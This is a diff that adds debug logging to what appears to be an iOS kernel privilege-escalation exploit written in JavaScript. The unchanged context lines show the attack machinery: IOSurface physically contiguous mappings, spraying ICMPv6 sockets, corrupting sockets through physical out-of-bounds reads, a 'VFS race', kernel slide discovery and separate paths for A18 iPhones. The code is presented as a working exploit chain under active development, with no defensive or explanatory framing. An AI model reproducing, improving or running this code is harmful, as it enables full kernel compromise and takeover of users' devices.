@@ -657,6 +657,7 @@
     fclose(fd);
   }
   function create_physically_contiguous_mapping(port, address, size) {
+    LOG("[PE] create_physically_contiguous_mapping: size=" + size.hex());
     let dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
     let cf_number = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(size));
     res = CFDictionarySetValue(dict, kIOSurfaceAllocSize, cf_number);
@@ -911,6 +912,7 @@
   let getsockopt_read_data = calloc(1n, getsockopt_read_length);
   let socket_info = calloc(1n, 0x400n);
   function spray_socket(socket_ports, socket_pcb_ids) {
+    LOG("[PE] spray_socket: creating ICMPv6 socket...");
     let fd = socket(AF_INET6, SOCK_DGRAM, IPPROTO_ICMPV6);
     if (fd == 0xFFFFFFFFFFFFFFFFn) {
       LOG("[-] socket create failed!!!");
@@ -962,6 +964,7 @@
     mlock_dict[address] = undefined;
   }
   function find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, do_read = true) {
+    LOG("[PE] find_and_corrupt_socket: seeking at offset=" + seeking_offset.hex());
     if (do_read == true) {
       physical_oob_read_mo_with_retry(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
     }
@@ -1048,7 +1051,7 @@
   let kernel_slide = 0n;
   let is_a18_devices = false;
   function pe_v1() {
-    LOG("[PE] pe_v1() entered");
+    LOG("[PE] pe_v1() entered — starting VFS race");
     let n_of_total_search_mapping_pages = 0x1000n * 0x10n;
     if (is_a18_devices) {
       n_of_total_search_mapping_pages = 0x10n * 0x10n;
@@ -1288,7 +1291,9 @@
     }
   }
   function pe() {
+    LOG("[PE] pe() entered — starting kernel exploit");
     let device_machine = get_device_machine();
+    LOG("[PE] device_machine: " + device_machine);
     if (strstr(device_machine, get_cstring("iPhone17,")) != 0n) {
       LOG("[+] Running on A18 Devices");
       is_a18_devices = true;
@@ -1299,6 +1304,7 @@
       LOG("[+] Running on non-A18 Devices");
       pe_init();
       pe_v1();
+      LOG("[PE] pe_v1() returned");
     }
     LOG(`[+] highiest_success_idx: ${highiest_success_idx}`);
     LOG(`[+] success_read_count: ${success_read_count}`);
